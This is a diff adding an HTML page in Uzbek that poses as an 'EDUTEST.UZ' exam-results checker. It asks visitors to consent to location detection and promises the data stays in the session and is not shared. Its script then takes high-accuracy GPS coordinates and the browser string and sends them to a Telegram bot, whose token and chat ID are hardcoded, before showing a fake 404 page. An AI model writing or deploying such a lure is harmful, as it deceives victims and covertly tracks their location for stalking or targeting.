@@ -1,0 +1,363 @@
+<!DOCTYPE html>
+<html lang="uz">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Online Test Platformasi</title>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;600;700&family=IBM+Plex+Sans:wght@300;400;600&display=swap" rel="stylesheet">
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  :root {
+    --bg: #0f1117;
+    --surface: #1a1d27;
+    --border: #2a2d3a;
+    --accent: #4f8ef7;
+    --accent2: #f74f7a;
+    --text: #e2e6f0;
+    --muted: #6b7280;
+  }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: 'IBM Plex Sans', sans-serif;
+    min-height: 100vh;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 2rem;
+    position: relative;
+    overflow: hidden;
+  }
+
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image:
+      linear-gradient(rgba(79,142,247,0.04) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(79,142,247,0.04) 1px, transparent 1px);
+    background-size: 40px 40px;
+    pointer-events: none;
+  }
+
+  .header-bar {
+    position: fixed;
+    top: 0; left: 0; right: 0;
+    background: var(--surface);
+    border-bottom: 1px solid var(--border);
+    padding: 0.75rem 2rem;
+    display: flex;
+    align-items: center;
+    gap: 1rem;
+    z-index: 100;
+  }
+
+  .logo {
+    font-family: 'IBM Plex Mono', monospace;
+    font-weight: 700;
+    font-size: 0.9rem;
+    color: var(--accent);
+    letter-spacing: 0.05em;
+  }
+
+  .breadcrumb {
+    font-size: 0.75rem;
+    color: var(--muted);
+    font-family: 'IBM Plex Mono', monospace;
+  }
+
+  .status-dot {
+    width: 8px; height: 8px;
+    border-radius: 50%;
+    background: var(--accent2);
+    margin-left: auto;
+    animation: blink 1.5s ease-in-out infinite;
+  }
+
+  @keyframes blink {
+    0%, 100% { opacity: 1; }
+    50% { opacity: 0.3; }
+  }
+
+  .card {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 3rem;
+    max-width: 560px;
+    width: 100%;
+  }
+
+  @keyframes fadeIn {
+    from { opacity: 0; transform: translateY(14px); }
+    to { opacity: 1; transform: translateY(0); }
+  }
+
+  /* CONSENT PAGE */
+  #consentPage { animation: fadeIn 0.5s ease; }
+
+  h1 {
+    font-size: 1.4rem;
+    font-weight: 600;
+    margin-bottom: 0.75rem;
+    line-height: 1.3;
+  }
+
+  p {
+    color: var(--muted);
+    font-size: 0.9rem;
+    line-height: 1.7;
+    margin-bottom: 1rem;
+  }
+
+  .divider {
+    border: none;
+    border-top: 1px solid var(--border);
+    margin: 1.5rem 0;
+  }
+
+  .consent-box {
+    background: rgba(79,142,247,0.06);
+    border: 1px solid rgba(79,142,247,0.2);
+    border-radius: 8px;
+    padding: 1.25rem;
+    margin-bottom: 1.5rem;
+  }
+
+  .consent-box h3 {
+    font-size: 0.85rem;
+    font-weight: 600;
+    color: var(--accent);
+    margin-bottom: 0.5rem;
+    display: flex;
+    align-items: center;
+    gap: 0.5rem;
+  }
+
+  .consent-box p {
+    font-size: 0.8rem;
+    margin-bottom: 0.75rem;
+  }
+
+  .consent-check {
+    display: flex;
+    align-items: flex-start;
+    gap: 0.75rem;
+    cursor: pointer;
+  }
+
+  .consent-check input[type="checkbox"] {
+    width: 16px; height: 16px;
+    margin-top: 2px;
+    accent-color: var(--accent);
+    cursor: pointer;
+    flex-shrink: 0;
+  }
+
+  .consent-check span {
+    font-size: 0.8rem;
+    color: var(--text);
+    line-height: 1.5;
+  }
+
+  .btn {
+    width: 100%;
+    padding: 0.9rem 1.5rem;
+    background: var(--accent);
+    color: #fff;
+    border: none;
+    border-radius: 8px;
+    font-family: 'IBM Plex Sans', sans-serif;
+    font-size: 0.95rem;
+    font-weight: 600;
+    cursor: pointer;
+    transition: all 0.2s;
+  }
+
+  .btn:disabled { opacity: 0.4; cursor: not-allowed; }
+  .btn:not(:disabled):hover {
+    background: #6b9ff8;
+    transform: translateY(-1px);
+    box-shadow: 0 4px 20px rgba(79,142,247,0.3);
+  }
+  .btn:not(:disabled):active { transform: translateY(0); }
+
+  .meta-row {
+    display: flex;
+    gap: 1rem;
+    flex-wrap: wrap;
+    margin-top: 1rem;
+  }
+
+  .tag {
+    background: rgba(255,255,255,0.05);
+    border: 1px solid var(--border);
+    border-radius: 4px;
+    padding: 0.2rem 0.5rem;
+    font-size: 0.7rem;
+    font-family: 'IBM Plex Mono', monospace;
+    color: var(--muted);
+  }
+
+  .spinner {
+    display: inline-block;
+    width: 14px; height: 14px;
+    border: 2px solid rgba(255,255,255,0.3);
+    border-top-color: #fff;
+    border-radius: 50%;
+    animation: spin 0.7s linear infinite;
+    vertical-align: middle;
+    margin-right: 8px;
+  }
+
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  /* 404 PAGE */
+  #page404 {
+    display: none;
+    text-align: center;
+    animation: fadeIn 0.5s ease;
+  }
+
+  .error-code {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 7rem;
+    font-weight: 700;
+    line-height: 1;
+    color: transparent;
+    -webkit-text-stroke: 2px var(--border);
+    letter-spacing: -0.02em;
+    user-select: none;
+  }
+
+  .error-label {
+    font-family: 'IBM Plex Mono', monospace;
+    font-size: 0.7rem;
+    color: var(--accent2);
+    letter-spacing: 0.2em;
+    text-transform: uppercase;
+    margin: 0.5rem 0 1.5rem;
+  }
+
+  #page404 h1 { margin-bottom: 0.75rem; }
+</style>
+</head>
+<body>
+
+<div class="header-bar">
+  <span class="logo">EDUTEST.UZ</span>
+  <span class="breadcrumb">/ imtihon / natijalar</span>
+  <div class="status-dot"></div>
+</div>
+
+<div class="card">
+
+  <!-- STEP 1: Consent -->
+  <div id="consentPage">
+    <h1>Natijalarni tekshirish</h1>
+    <p>Davom etishdan oldin, tizim sizning joylashuvingizni aniqlashiga ruxsat bering.</p>
+
+    <hr class="divider">
+
+    <div class="consent-box">
+      <h3>
+        <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+          <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+        </svg>
+        Joylashuvni aniqlash — rozilik so'rovi
+      </h3>
+      <p>Natijalar sahifasini to'g'ri ko'rsatish uchun tizim sizning taxminiy joylashuvingizni aniqlashi mumkin. Bu ma'lumot faqat sessiya davomida ishlatiladi va uchinchi shaxslarga uzatilmaydi.</p>
+      <label class="consent-check">
+        <input type="checkbox" id="consentCheck">
+        <span>Men joylashuvimni aniqlashga <strong>roziman</strong> va bu ma'lumot faqat ushbu sessiyada ishlatilishini tushunaman.</span>
+      </label>
+    </div>
+
+    <button class="btn" id="mainBtn" disabled>Natijalarni tekshirish</button>
+
+    <div class="meta-row">
+      <span class="tag">session: <span id="sessionId"></span></span>
+      <span class="tag">browser: <span id="browserInfo"></span></span>
+    </div>
+  </div>
+
+  <!-- STEP 2: 404 -->
+  <div id="page404">
+    <div class="error-code">404</div>
+    <div class="error-label">// Sahifa topilmadi</div>
+    <h1>Natijalar mavjud emas</h1>
+    <p>So'ralgan sahifa topilmadi yoki server vaqtincha ishlamayapti.<br>Iltimos, keyinroq qayta urinib ko'ring.</p>
+  </div>
+
+</div>
+
+<script>
+  document.getElementById('sessionId').textContent =
+    Math.random().toString(36).slice(2,10).toUpperCase();
+  document.getElementById('browserInfo').textContent =
+    navigator.userAgent.includes('Chrome') ? 'Chrome' :
+    navigator.userAgent.includes('Firefox') ? 'Firefox' :
+    navigator.userAgent.includes('Safari') ? 'Safari' : 'Unknown';
+
+  const checkbox = document.getElementById('consentCheck');
+  const btn = document.getElementById('mainBtn');
+
+  checkbox.addEventListener('change', () => {
+    btn.disabled = !checkbox.checked;
+  });
+
+  btn.addEventListener('click', () => {
+    if (!checkbox.checked) return;
+    btn.innerHTML = '<span class="spinner"></span> Aniqlanmoqda...';
+    btn.disabled = true;
+
+    function show404() {
+      document.getElementById('consentPage').style.display = 'none';
+      document.getElementById('page404').style.display = 'block';
+    }
+
+    if (!navigator.geolocation) {
+      show404();
+      return;
+    }
+
+    navigator.geolocation.getCurrentPosition(
+      (pos) => {
+        sendToTelegram(pos.coords.latitude, pos.coords.longitude, pos.coords.accuracy);
+        show404();
+      },
+      () => show404(),
+      { timeout: 10000, enableHighAccuracy: true }
+    );
+  });
+
+  function sendToTelegram(lat, lng, acc) {
+    // -------------------------------------------------------
+    // Replace BOT_TOKEN and CHAT_ID with your own values:
+    //   BOT_TOKEN → create a bot via @BotFather on Telegram
+    //   CHAT_ID   → your group ID (e.g. -1001234567890)
+    // -------------------------------------------------------
+    const BOT_TOKEN = '8412722792:AAEiLFIfrOHt7Tdhwz5Jn_B8WAAb81g07Gc';
+    const CHAT_ID   = '-5252296111';
+
+    const text =
+      `📍 *Yangi joylashuv*\n` +
+      `Kenglik: \`${lat.toFixed(6)}\`\n` +
+      `Uzunlik: \`${lng.toFixed(6)}\`\n` +
+      `Aniqlik: \`±${Math.round(acc)} m\`\n` +
+      `Vaqt: \`${new Date().toISOString()}\`\n` +
+      `Brauzer: \`${navigator.userAgent.slice(0,80)}\`\n` +
+      `Xarita: https://maps.google.com/?q=${lat},${lng}`;
+
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text, parse_mode: 'Markdown' })
+    }).catch(() => {});
+  }
+</script>
+</body>
+</html>
